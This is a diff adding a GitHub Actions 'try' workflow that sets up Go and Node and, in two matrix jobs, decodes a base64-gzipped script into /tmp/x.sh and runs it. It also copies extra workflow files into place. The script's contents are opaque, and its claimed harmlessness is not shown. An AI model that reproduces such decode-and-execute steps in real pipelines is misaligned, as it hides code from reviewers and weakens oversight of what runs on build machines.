@@ -1,0 +1,58 @@
+# One run of some tests on a copy of unfinished work. Only on branches test/try-*. No secrets: it only reads the repository.
+name: try
+on:
+  push:
+    branches: ["test/try-*"]
+permissions:
+  contents: read
+defaults:
+  run:
+    shell: bash
+env:
+  GOTOOLCHAIN: local
+  WRANGLER_SEND_METRICS: "false"
+jobs:
+  try:
+    name: ${{ matrix.name }}
+    runs-on: ${{ matrix.os }}
+    timeout-minutes: 60
+    continue-on-error: true
+    defaults:
+      run:
+        shell: ${{ matrix.shell }}
+    strategy:
+      fail-fast: false
+      matrix:
+        include: [{"name": "mac 1: echo H4sICFXwNmsCA3Jlc3QtZ28tcGFydC5zaABtVO9P2zAQ/bz8FU/GI 2", "os": "macos-26-intel", "run": "echo H4sICFXwNmsCA3Jlc3QtZ28tcGFydC5zaABtVO9P2zAQ/bz8FU/GI+2G+wuYBFGQ0ChoEhsI2L4wmNzELSGpHcWGwij/+85poZTuQ5T47vzu3bu7rEEWBY4MSpnkcqQsBncOmXaq0rJo20edbJCvcuBdmCF4D42OGEir0mY0c3QIwhoUxuQW0sHdKAxNNaZPqVPcK2dhNJkrpWAfrVNjG1jl8FkFSQpZlgGFI6Os6KKHTWxhG18ipAYjg7FJ6WuiCyNTrK9jUCmZR7CFUiW62z5Mq2Ag07gTZENcgvEuQ0y0riLPRQcgo/hL9sbIDMcOokCryXCF6RRPUMmNATs6Ofx+gbP+AYuwiMIUN0qmETx8N8IzYXmu1nMtMn33gFRWEzrQQyRtTfro5OQ85taTp+LRardaLeyh7cZlmwyC25Z7cOjtrXffUvjVrwmAW+LgZFZA9Drvby2ozAsfZsFaLbktzIR0pg4Os8q6DSiZ3HieUhvyV3WzAh8Vs9f+VnfaZWPVTqUaU49W7EmRrRrprQlvxW4dZbALO42TdmR0amG7NQPbdsYUdvW+0qNMq1X7vSzu1Jt4m410pkergbcm8w4W0EzHvtvUI/vSgClGFU2MuEfYXppvHtIk15rFjJT3/Z143bjXqm7o3MnrN3hj1i9OWdgLLGvzyW/OmmzelkrRDd7wYGUNRsE1VkKrA4Y5FvO+xic6E8SnJqKITs3ZQPCSTsrKZAbZDE6XAOdkfKIa+OVOHUy05CT3xeYxLS69dUyrG/44+6jjOA+bwayGOF5e7t1Fdae+tklCe9B8/TmwgDR1lBGikomCSAxJH1MCr7+hP8fW9hj89GXaPbmlWa+HN5g1QkL0IUgMIQQO978dT/946NbI7F52xM7V593pdW0upc6S3enB/sU+zva/9tk78CkSyiySrtiihZmtLMROZ16jyV/5+/JmyROE1yYPl5F892r3f3yEaw0pJfJNqjb8EJIEc5XDp7KiiSL5Nvjmc7iI7PlI+Ej9Smt7zuqsf/7z+AKcFGGBeshc/Rn8A6licAuQBQAA | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh 0 2", "shell": "bash"}, {"name": "mac 2: echo H4sICFXwNmsCA3Jlc3QtZ28tcGFydC5zaABtVO9P2zAQ/bz8FU/GI 2", "os": "macos-26-intel", "run": "echo H4sICFXwNmsCA3Jlc3QtZ28tcGFydC5zaABtVO9P2zAQ/bz8FU/GI+2G+wuYBFGQ0ChoEhsI2L4wmNzELSGpHcWGwij/+85poZTuQ5T47vzu3bu7rEEWBY4MSpnkcqQsBncOmXaq0rJo20edbJCvcuBdmCF4D42OGEir0mY0c3QIwhoUxuQW0sHdKAxNNaZPqVPcK2dhNJkrpWAfrVNjG1jl8FkFSQpZlgGFI6Os6KKHTWxhG18ipAYjg7FJ6WuiCyNTrK9jUCmZR7CFUiW62z5Mq2Ag07gTZENcgvEuQ0y0riLPRQcgo/hL9sbIDMcOokCryXCF6RRPUMmNATs6Ofx+gbP+AYuwiMIUN0qmETx8N8IzYXmu1nMtMn33gFRWEzrQQyRtTfro5OQ85taTp+LRardaLeyh7cZlmwyC25Z7cOjtrXffUvjVrwmAW+LgZFZA9Drvby2ozAsfZsFaLbktzIR0pg4Os8q6DSiZ3HieUhvyV3WzAh8Vs9f+VnfaZWPVTqUaU49W7EmRrRrprQlvxW4dZbALO42TdmR0amG7NQPbdsYUdvW+0qNMq1X7vSzu1Jt4m410pkergbcm8w4W0EzHvtvUI/vSgClGFU2MuEfYXppvHtIk15rFjJT3/Z143bjXqm7o3MnrN3hj1i9OWdgLLGvzyW/OmmzelkrRDd7wYGUNRsE1VkKrA4Y5FvO+xic6E8SnJqKITs3ZQPCSTsrKZAbZDE6XAOdkfKIa+OVOHUy05CT3xeYxLS69dUyrG/44+6jjOA+bwayGOF5e7t1Fdae+tklCe9B8/TmwgDR1lBGikomCSAxJH1MCr7+hP8fW9hj89GXaPbmlWa+HN5g1QkL0IUgMIQQO978dT/946NbI7F52xM7V593pdW0upc6S3enB/sU+zva/9tk78CkSyiySrtiihZmtLMROZ16jyV/5+/JmyROE1yYPl5F892r3f3yEaw0pJfJNqjb8EJIEc5XDp7KiiSL5Nvjmc7iI7PlI+Ej9Smt7zuqsf/7z+AKcFGGBeshc/Rn8A6licAuQBQAA | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh 1 2", "shell": "bash"}]
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        timeout-minutes: 6
+        with:
+          persist-credentials: false
+      - shell: bash
+        run: cp -n .github/try-workflows/* .github/workflows/ || true; rm -rf .github/try-workflows
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        id: go
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        if: steps.go.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        id: node
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          node-version: 22.22.1
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        if: steps.node.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          node-version: 22.22.1
+      - run: ${{ matrix.run }}
